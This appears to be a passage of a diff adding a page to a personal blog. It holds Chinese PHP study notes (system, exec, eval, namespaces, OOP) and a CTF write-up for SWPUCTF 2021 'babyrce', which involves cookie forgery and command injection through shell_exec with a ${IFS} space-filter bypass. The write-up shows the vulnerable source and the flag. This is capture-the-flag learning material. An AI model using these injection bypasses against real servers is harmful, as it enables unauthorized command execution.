+    echo &quot;key  为 &quot; . $key . &quot;，对应的 value 为 &quot;. $value . PHP_EOL;
+}
+?&gt;
+</code></pre>
+<h1>函数</h1>
+<h2>变量函数</h2>
+<p>变量函数是指在 PHP 中，将一个<strong>变量作为函数名</strong>来调用的函数。</p>
+<pre><code class="language-php">&lt;?php
+function foo() {
+    echo &quot;In foo()&lt;br /&gt;\n&quot;;
+}
+
+function bar($arg = '')     //$arg = '' ，这是一个可选参数，如果没有传入实参，它默认被赋值为空字符串 ''
+{
+    echo &quot;In bar(); argument was '$arg'.&lt;br /&gt;\n&quot;;
+}
+
+// 使用 echo 的包装函数
+function echoit($string)
+{
+    echo $string;
+}
+
+$func = 'foo';
+$func();        // 调用 foo()
+
+$func = 'bar';
+$func('test');  // 调用 bar()
+
+$func = 'echoit';
+$func('test');  // 调用 echoit()
+?&gt;
+</code></pre>
+<h2>highlight_file()</h2>
+<p>highlight_file() 是一个函数，用于对文件进行语法<strong>==高亮显示==</strong>。</p>
+<p><code>highlight_file(__FILE__);</code> 语法<strong>高亮显示</strong>当前代码。</p>
+<h2>system()</h2>
+<p><code>system()</code> 是 PHP 中用于执行外部程序的一个函数。即让操作系统去运行一个<strong>==可执行文件==</strong>或 <strong>==shell 命令==</strong>（例如 <code>ls</code>、<code>dir</code>、<code>cat</code>、<code>ping</code> 等），就像你在命令行终端输入命令一样。</p>
+<p><code>system('ls ')</code> 列出当前目录下的文件。</p>
+<pre><code class="language-php">system(string $command, int &amp;$result_code = null): string|false
+</code></pre>
+<p>括号内的命令是字符串，因此要用引号</p>
+<pre><code>$filename = &quot;test.txt&quot;;
+system(&quot;cat $filename&quot;);   // 双引号，变量被解析 → 执行 cat test.txt
+system('cat $filename');   // 单引号，变量不解析 → 执行 cat $filename（会报错，因为 shell 没有 $filename 变量）
+system(&quot;cat &quot; . $filename); // 用单引号涵盖固定部分，变量拼接，同样有效
+
+
+</code></pre>
+<h2>Shell中的引号</h2>
+<h3>双引号</h3>
+<p>双引号是<strong>弱引用</strong></p>
+<ul>
+<li><strong>保留空格</strong> 和大部分特殊字符的字面含义（比如 <code>*</code>、<code>?</code>、<code>[ ]</code> 不再作为通配符）。</li>
+<li><strong>允许变量扩展</strong>（<code>$var</code> 或 <code>${var}</code>）和<strong>命令替换</strong>（<code>cmd</code> 或 <code>$(cmd)</code>）。</li>
+<li>允许转义某些字符（如 <code>\$</code> 表示字面 <code>$</code>，<code>\"</code> 表示字面 <code>"</code>，<code>\\</code> 表示字面 <code>\</code>）。</li>
+</ul>
+<pre><code class="language-shell">name=&quot;world&quot;
+echo &quot;Hello $name&quot;      # 输出 Hello world
+echo &quot;Today is $(date)&quot; # 执行 date 命令并输出结果
+echo &quot;*&quot;                # 输出 *，而不是当前目录的文件列表
+</code></pre>
+<h3>单引号</h3>
+<p>单引号是<strong>强引用</strong>（所有字符原样保留）</p>
+<pre><code class="language-php">echo 'Hello $name'      # 输出 Hello $name，变量不扩展
+</code></pre>
+<h2>eval</h2>
+<p><code>eval()</code> 是一个特殊的函数，它能够将字符串作为 <strong>PHP 代码</strong>来执行。</p>
+<p><code>eval ( string $code )</code></p>
+<p>$code <strong>不能包含</strong>php的打开和关闭标签（如<?php   ?>）</p>
+<p>且必须用<strong>==分号==</strong> ;正确终止</p>
+<p>如果代码执行成功，返回 <code>NULL</code>，除非在执行的代码中调用了 <code>return</code> 语句，则该 <code>return</code> 的值就是 <code>eval()</code> 的<strong>返回值</strong>。</p>
+<p>若执行的代码存在<strong>语法错误</strong>，会直接导致<strong>==脚本终止运行==</strong>。</p>
+<h2>fputs()和fwrite()</h2>
+<p>作用 <code>fputs()</code> 是 <code>fwrite()</code> 的别名，向文件句柄中写入内容。</p>
+<p><code>fputs(resource $handle, string $string, int $length = ?)</code></p>
+<p>向一个文件中写入内容</p>
+<p>第一个参数是文件的句柄，第二个参数是要写入的字符串。最后一个参数可无。</p>
+<p><strong>返回值</strong>：写入的<strong>字节数</strong>，失败返回 <code>false</code>。</p>
+<h2>fopen()</h2>
+<p><strong>作用</strong>：打开文件或 URL。</p>
+<p><strong>语法</strong>：</p>
+<pre><code class="language-php">fopen(string $filename, string $mode)
+</code></pre>
+<p><code>$filename</code>：文件路径，这里是 <code>'mooyuan.php'</code>。</p>
+<p><code>$mode</code>：打开模式，<code>'w'</code> 表示 <strong>只写方式写入</strong>，从文件开头开始，若文件不存在则尝试创建，若存在则清空内容。</p>
+<p><strong>返回值</strong>：</p>
+<p>成功返回文件句柄（resource 类型），供 <code>fputs</code> / <code>fwrite</code> 等函数使用。</p>
+<p>失败返回 <code>false</code>。</p>
+<h2>strpos()</h2>
+<pre><code class="language-php">strpos(string $haystack, string $needle, int $offset = 0): int|false
+</code></pre>
+<ul>
+<li><strong><code>$haystack</code></strong>：被搜索的字符串</li>
+<li><strong><code>$needle</code></strong>：要查找的子串</li>
+<li><strong><code>$offset</code></strong>：可选，从哪个位置开始搜索（整数）</li>
+<li><strong>返回值</strong>：</li>
+<li>找到时返回<strong>首次出现的位置索引（从 0 开始）</strong></li>
+<li>未找到时返回 <strong><code>false</code></strong></li>
+</ul>
+<h2>include()</h2>
+<p>include()就相当于把<strong>包含的文件内容</strong>加载到了<strong>当前文件</strong>里</p>
+<p>实际上include不是函数，而是<strong>语言构造器</strong>，后面可以不加括号</p>
+<h2>phpinfo()</h2>
+<p>输出当前php环境的配置信息</p>
+<h2>isset()</h2>
+<p>是 PHP 中非常常用的内置函数，用于检测变量是否已设置并且不是 <code>null</code></p>
+<p><strong>返回值</strong></p>
+<ul>
+<li><strong><code>true</code></strong>：变量存在且其值不为 <code>null</code></li>
+<li><strong><code>false</code></strong>：变量不存在，或者存在但值为 <code>null</code></li>
+</ul>
+<h2>null和空字符</h2>
+<ul>
+<li><strong><code>null</code></strong> 表示“空值”或“无值”，它不属于字符串类型，而是独立的数据类型（<code>NULL</code>）。</li>
+<li><strong><code>""</code></strong> 表示“空字符串”，是一个长度为 0 的字符串，属于字符串类型。</li>
+</ul>
+<h2>exec()</h2>
+<p>exec()函数用于<strong>==执行外部命令==</strong>    </p>
+<p>第一个参数是要<strong>执行的命令</strong></p>
+<p>第二个参数是用于存储命令输出结果的数组（每行输出作为<strong>数组的一个元素</strong>）</p>
+<ul>
+<li><strong>如果使用 <code>exec()</code>、<code>passthru()</code></strong>：它们默认<strong>不经过 shell</strong>，所以无论反引号还是 <code>$()</code> 都不会被解析，命令替换确实无效。</li>
+<li><strong>如果使用 <code>shell_exec()</code>、<code>system()</code>、反引号运算符</strong>：它们会调用 shell，此时反引号和 <code>$()</code> 是<strong>有效</strong>的命令分隔/替换方式，除非额外做了转义或过滤。</li>
+</ul>
+<h2>preg_match_all()</h2>
+<pre><code class="language-php">preg_match_all(string $pattern, string $subject, array &amp;$matches = null): int|false
+</code></pre>
+<ul>
+<li><strong><code>$pattern</code></strong>：正则表达式模式（需包含定界符，如 <code>/.../</code>）。</li>
+<li><strong><code>$subject</code></strong>：被搜索的字符串。</li>
+<li><strong><code>$matches</code></strong>（引用传递）：存储匹配结果的数组。结构由 <code>$flags</code> 决定。</li>
+</ul>
+<pre><code class="language-php">preg_match_all(&quot;/ /&quot;, $ip, $m)
+</code></pre>
+<p><strong>返回值</strong></p>
+<ul>
+<li>返回<strong>完整匹配的次数</strong>（即使子组也可能匹配，但计数是完整匹配的次数）。</li>
+<li>如果发生错误（如正则编译失败），返回 <code>false</code>。</li>
+</ul>
+<h1>trait</h1>
+<p><strong>Trait</strong> 是 PHP 提供的一种<strong>==代码复用机制==</strong>，用于解决 PHP 单继承（一个类只能继承一个父类）的限制。</p>
+<pre><code class="language-php">trait Logger {
+    public function log($msg) {
+        echo &quot;Log: $msg&quot;;
+    }
+}
+
+trait Timestamp {
+    public function getTime() {
+        return date('Y-m-d H:i:s');
+    }
+}
+
+class User {
+    use Logger, Timestamp;  // 同时引入两个 trait
+}
+
+$user = new User();
+$user-&gt;log(&quot;User created&quot;);    // Log: User created
+echo $user-&gt;getTime();          // 2026-04-25 ... 
+</code></pre>
+<h1>魔数常量</h1>
+<h2><strong>TRAIT</strong></h2>
+<p><code>__TRAIT__</code> 是 PHP 的一个<strong>魔术常量</strong>，它返回当前 <strong>trait</strong> 的完整名称。</p>
+<table>
+<thead>
+<tr>
+<th>名称</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong><strong>LINE</strong></strong></td>
+<td>php文件中当前行号</td>
+</tr>
+<tr>
+<td><strong><strong>FILE</strong></strong></td>
+<td>文件的完整路径和文件名</td>
+</tr>
+<tr>
+<td><strong><strong>DIR</strong></strong></td>
+<td>目录</td>
+</tr>
+<tr>
+<td><strong><strong>FUNCTION</strong></strong></td>
+<td>返回函数被定义时的名字</td>
+</tr>
+<tr>
+<td>__<strong>CLASS</strong></td>
+<td>返回类的名字</td>
+</tr>
+<tr>
+<td><strong><strong>TRAIT</strong></strong></td>
+<td>返回TRAIT的名字</td>
+</tr>
+<tr>
+<td><strong><strong>METHOD</strong></strong></td>
+<td>返回方法名</td>
+</tr>
+<tr>
+<td><strong><strong>NAMESPACE</strong></strong></td>
+<td>返回命名空间的名字</td>
+</tr>
+</tbody>
+</table>
+<h2><code>__FILE__</code></h2>
+<p><code>__FILE__</code> 是一个魔法常量，它代表当前文件的<strong>完整路径和文件名</strong>。</p>
+<h1>命名空间</h1>
+<p>命名空间解决了重名问题</p>
+<p>命名空间相当于给代码加上了<strong>==路径前缀==</strong>，让不同模块的同名类可以共存。</p>
+<p>文件的第一个代码必须是<code>namespace()</code></p>
+<pre><code class="language-php">&lt;?php
+namespace MyProject;
+// ... 其他代码
+
+// 错误（前面有 HTML 或空行）
+&lt;html&gt;
+&lt;?php
+namespace MyProject;  // 致命错误
+</code></pre>
+<p>一个文件中可以定义<strong>多个命名空间</strong>（但<strong>不推荐</strong>）。推荐<strong>一个文件只定义==一个命名空间==</strong>，方便自动加载。</p>
+<h2>三种名称解析方式</h2>
+<p>假设当前命名空间为 <code>App\Controller</code>，我们看三种写法的解析结果</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">写法</th>
+<th style="text-align: left;">示例</th>
+<th style="text-align: left;">解析结果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;">非限定名称</td>
+<td style="text-align: left;"><code>new User()</code></td>
+<td style="text-align: left;"><code>App\Controller\User</code></td>
+</tr>
+<tr>
+<td style="text-align: left;">限定名称</td>
+<td style="text-align: left;"><code>new Admin\User()</code></td>
+<td style="text-align: left;"><code>App\Controller\Admin\User</code></td>
+</tr>
+<tr>
+<td style="text-align: left;">完全限定名称</td>
+<td style="text-align: left;"><code>new \App\Model\User()</code></td>
+<td style="text-align: left;"><code>App\Model\User</code>（前面反斜杠表示绝对路径）</td>
+</tr>
+</tbody>
+</table>
+<p>函数和变量会回<strong>退到全局</strong></p>
+<pre><code class="language-php">namespace App\Util;
+
+function strlen($str) {
+    return \strlen($str) - 1;
+}
+
+echo strlen('hi');   // 调用当前空间的 strlen，输出 1
+echo \strlen('hi');  // 调用全局 strlen，输出 2
+echo PHP_VERSION;    // 当前空间没有此常量，自动回退到全局常量
+</code></pre>
+<p>但是<strong>类名不会</strong></p>
+<pre><code class="language-php">namespace App\Util;
+$arr = new ArrayObject();  // 致命错误：找不到 App\Util\ArrayObject
+$arr = new \ArrayObject(); // 正确
+</code></pre>
+<h2>use用法</h2>
+<p><strong>基本用法</strong></p>
+<pre><code class="language-php">use App\Model\User;   //导入类
+</code></pre>
+<p><strong>一行导入多个</strong></p>
+<pre><code class="language-php">use App\Model\{User, Article, Comment};  // PHP 7+ 语法
+</code></pre>
+<p><strong>导入函数和常量</strong></p>
+<pre><code class="language-php">use function App\Helper\formatDate;
+use const App\Config\APP_NAME;
+</code></pre>
+<p><strong>导入对动态类名无效</strong></p>
+<pre><code class="language-php">use App\Model\User;
+
+$className = 'User';
+$obj = new $className();   // 错误！解析为当前空间下的 \App\Controller\User
+// 必须使用完全限定名的字符串：
+$className = '\App\Model\User';
+$obj = new $className();   // 正确
+</code></pre>
+<h2>namespace</h2>
+<p>类似于this</p>
+<pre><code class="language-php">namespace App\Util;
+
+namespace\foo();              // 调用 App\Util\foo()
+new namespace\MyClass();      // 实例化 App\Util\MyClass
+</code></pre>
+<h1>析构函数</h1>
+<p>析构函数(destructor) 与构造函数相反，当对象<strong>结束其生命周期时</strong>（例如对象所在的函数已调用完毕），系统<strong>==自动执行==析构函数</strong>。</p>
+<pre><code class="language-php">
+   function __destruct() {
+       print &quot;销毁 &quot; . $this-&gt;name . &quot;\n&quot;;
+   }
+</code></pre>
+<h1>继承</h1>
+<p>PHP 使用关键字 <strong>extends</strong> 来<strong>==继承一个类==</strong>，PHP 不支持多继承</p>
+<pre><code class="language-php">&lt;?php 
+// 子类扩展站点类别
+class Child_Site extends Site {
+   var $category;
+
+    function setCate($par){
+        $this-&gt;category = $par;
+    }
+
+    function getCate(){
+        echo $this-&gt;category . PHP_EOL;
+    }
+}
+</code></pre>
+<h1>方法重写</h1>
+<p>如果<strong>从父类继承的方法</strong>不能满足子类的需求，可以<strong>对其进行改写</strong>，这个过程叫<strong>方法的覆盖</strong>（override），也称为<strong>==方法的重写==</strong>。</p>
+<pre><code class="language-php">function getUrl() {
+   echo $this-&gt;url . PHP_EOL;
+   return $this-&gt;url;
+}
+</code></pre>
+<p><strong>重写方法</strong></p>
+<h1>访问控制</h1>
+<p>PHP 对属性或方法的访问控制，是通过在前面添加关键字 public（公有），protected（受保护）或 private（私有）来实现的。</p>
+<ul>
+<li><strong>public（公有）：</strong>公有的类成员可以在<strong>任何地方</strong>被访问。</li>
+<li><strong>protected（受保护）：</strong>受保护的类成员则可以被<strong>其自身</strong>以及<strong>其子类和父类</strong>访问。</li>
+<li><strong>private（私有）：</strong>私有的类成员则只能被<strong>其定义所在的类</strong>访问。</li>
+</ul>
+<p>类中的方法可以被定义为公有，私有或受保护。如果<strong>没有设置这些关键字</strong>，则该方法默认为<strong>==公有==</strong>。</p>
+<p>类属性必须定义为公有，受保护，私有之一。如果用 <strong>var</strong> 定义，则被视为<strong>==公有==</strong>。</p>
+<h1>接口</h1>
+<p>使用<strong>接口</strong>（interface），可以指定某个类<strong>==必须实现哪些方法==</strong>，但<strong>不需要定义</strong>这些方法的<strong>具体内容</strong>。</p>
+<p>接口是通过 <strong>interface</strong> 关键字来定义的，就像定义一个标准的类一样，但其中定义所有的<strong>==方法都是空的==</strong>。</p>
+<p>要实现一个接口，使用 <strong>implements</strong> 操作符。</p>
+<pre><code class="language-php4">&lt;?php
+
+// 声明一个'iTemplate'接口
+interface iTemplate
+{
+    public function setVariable($name, $var);
+    public function getHtml($template);
+}
+
+
+// 实现接口
+class Template implements iTemplate
+{
+    private $vars = array();
+
+    public function setVariable($name, $var)
+    {
+        $this-&gt;vars[$name] = $var;
+    }
+
+    public function getHtml($template)
+    {
+        foreach($this-&gt;vars as $name =&gt; $value) {
+            $template = str_replace('{' . $name . '}', $value, $template);
+        }
+
+        return $template;
+    }
+}
+</code></pre>
+<h1>常量</h1>
+<p>在定义和使用常量的时候<strong>不需要使用</strong> $ 符号。</p>
+<pre><code class="language-php">&lt;?php
+class MyClass
+{
+    const constant = '常量值';
+
+    function showConstant() {
+        echo  self::constant . PHP_EOL;    //使用常量
+    }
+}
+
+</code></pre>
+<p><code>::</code> 是范围解析操作符，用来引用类的静态成员（常量、静态属性、静态方法）</p>
+<p><code>self</code> 指向类自身（类似 <code>MyClass</code>），而不是某个实例。</p>
+<h1>抽象类</h1>
+<p>任何一个类，如果它里面至少有一个<strong>方法是被声明为抽象的</strong>，那么这个类就必须被声明为<strong>抽象的</strong>。</p>
+<p>主要作用：作为基类，<strong>强制子类==必须实现==其中的抽象方法</strong>。</p>
+<p><strong>==不能被实例化==</strong></p>
+<h2>抽象方法</h2>
+<p>只声明了其==<strong>调用方式（参数）</strong>==，没定义其<strong>具体的功能实现</strong>。</p>
+<p>(需要在子类中自己写<strong>具体的方法</strong>)</p>
+<p>在子类中这些方法的访问控制必须<strong>和父类中一样</strong>（<strong>或者更为宽松</strong>）</p>
+<pre><code class="language-php">&lt;?php
+abstract class AbstractClass
+{
+ // 强制要求子类定义这些方法
+    abstract protected function getValue();
+    abstract protected function prefixValue($prefix);
+
+    // 普通方法（非抽象方法）
+    public function printOut() {
+        print $this-&gt;getValue() . PHP_EOL;
+    }
+}
+</code></pre>
+<h1>Static</h1>
+<p>声明类属性或方法为 static(静态)，就可以<strong>不实例化类</strong>而直接访问。</p>
+<p>静态属性<strong>不能通过一个类已实例化的对象来访问</strong>（但<strong>静态方法可以</strong>）。</p>
+<pre><code class="language-php">&lt;?php
+class Foo {
+  public static $my_static = 'foo';
+
+  public function staticValue() {
+     return self::$my_static;
+  }
+}
+
+print Foo::$my_static . PHP_EOL;
+$foo = new Foo();
+
+print $foo-&gt;staticValue() . PHP_EOL;
+?&gt;    
+</code></pre>
+<h1>Final</h1>
+<p>PHP 5 新增了一个 final 关键字。如果父类中的方法被声明为 final，则<strong>子类无法覆盖该方法</strong>。如果一个类被声明为 final，则<strong>==不能被继承==</strong>。</p>
+<pre><code class="language-php">&lt;?php
+class BaseClass {
+   public function test() {
+       echo &quot;BaseClass::test() called&quot; . PHP_EOL;
+   }
+
+   final public function moreTesting() {
+       echo &quot;BaseClass::moreTesting() called&quot;  . PHP_EOL;
+   }
+}
+
+class ChildClass extends BaseClass {
+   public function moreTesting() {
+       echo &quot;ChildClass::moreTesting() called&quot;  . PHP_EOL;
+   }
+}
+// 报错信息 Fatal error: Cannot override final method BaseClass::moreTesting()
+?&gt;
+</code></pre>
+<p>上述代码会报错</p>
+<h1>调用父类构造方法</h1>
+<p>PHP 不会在子类的构造方法中自动的调用父类的构造方法。要执行父类的构造方法，需要在子类的构造方法中调用 <strong>parent::__construct()</strong> 。</p>
+<pre><code class="language-php">&lt;?php
+class BaseClass {
+   function __construct() {
+       print &quot;BaseClass 类中构造方法&quot; . PHP_EOL;
+   }
+}
+class SubClass extends BaseClass {
+   function __construct() {
+       parent::__construct();  // 子类构造方法不能自动调用父类的构造方法
+       print &quot;SubClass 类中构造方法&quot; . PHP_EOL;
+   }
+}
+</code></pre>
+<h1>allow_url_open = On</h1>
+<p><code>allow_url_open = On</code></p>
+<ul>
+<li><strong>含义</strong>：允许PHP的文件系统函数（如 <code>fopen()</code>, <code>file_get_contents()</code>, <code>copy()</code> 等）处理<strong>远程资源</strong>（如HTTP、FTP URL）。</li>
+<li><strong>开启后的能力</strong>：正常的程序可以更方便地获取远程内容。</li>
+</ul>
+<h1>allow_url_include = On</h1>
+<ul>
+<li><strong>含义</strong>：允许 <code>include</code>, <code>require</code>, <code>include_once</code>, <code>require_once</code> 等语句包含<strong>远程资源</strong>（如HTTP、FTP URL）作为代码执行。</li>
+</ul>
+            </div>
+        </section>
+        <section id="src-3">
+            <h2 class="board-src-title">Cookie RCE 题解</h2>
+            <p class="board-src-note">题目描述、解题过程与 Flag</p>
+            <div class="content md-body">
+<h1>RCE</h1>
+<h2>[SWPUCTF 2021 新生赛]babyrce</h2>
+<h3>题目描述</h3>
+<h4>Cookie 伪造 + 命令注入</h4>
+<p>第一层通过 Cookie 绕过访问隐藏页面，第二层利用命令注入漏洞并在空格被过滤的情况下读取 flag 文件。</p>
+<h3>解题过程</h3>
+<h4>第一关：Cookie 绕过</h4>
+<p>访问首页，直接显示 PHP 源码：</p>
+<pre><code class="language-php">&lt;?php
+error_reporting(0);
+header(&quot;Content-Type:text/html;charset=utf-8&quot;);
+highlight_file(__FILE__);
+if($_COOKIE['admin']==1) 
+{
+    include &quot;../next.php&quot;;
+}
+else
+    echo &quot;小饼干最好吃啦！&quot;;
+?&gt;
+</code></pre>
+<p>页面提示"小饼干最好吃啦！"（Cookies are the best!），提示和 Cookie 相关。代码逻辑很清晰：只要携带 <code>admin=1</code> 的 Cookie，就会 <code>include "../next.php"</code>。</p>
+<p>携带 Cookie 访问后，页面底部多出了一个文件名：<code>rasalghul.php</code>。</p>
+<p><img alt="image-20260716111706528" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260716111706528.png" /></p>
+<h4>第二关：命令注入（空格过滤绕过）</h4>
+<p>访问 <code>rasalghul.php</code>，同样显示源码：</p>
+<pre><code class="language-php">&lt;?php
+error_reporting(0);
+highlight_file(__FILE__);
+if (isset($_GET['url'])) {
+  $ip=$_GET['url'];
+  if(preg_match(&quot;/ /&quot;, $ip)){
+      die('nonono');
+  }
+  $a = shell_exec($ip);
+  echo $a;
+}
+?&gt;
+</code></pre>
+<p>这是一个典型的命令注入漏洞，但是空格被 <code>preg_match("/ /", $ip)</code> 过滤了。绕过方法有很多，这里使用 Shell 的 <code>${IFS}</code>（Internal Field Separator）变量替代空格。</p>
+<p>首先列根目录找 flag 文件：</p>
+<p><img alt="image-20260716111758322" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260716111758322.png" /></p>
+<p>发现根目录下有一个可疑文件 <code>/flllllaaaaaaggggggg</code>（45 字节），正是 flag：</p>
+<p><img alt="image-20260716111822375" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260716111822375.png" /></p>
+<h2>Flag</h2>
+<pre><code>NSSCTF{4290bf34-1ff1-401b-879f-28a1fa41d41c}
+</code></pre>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
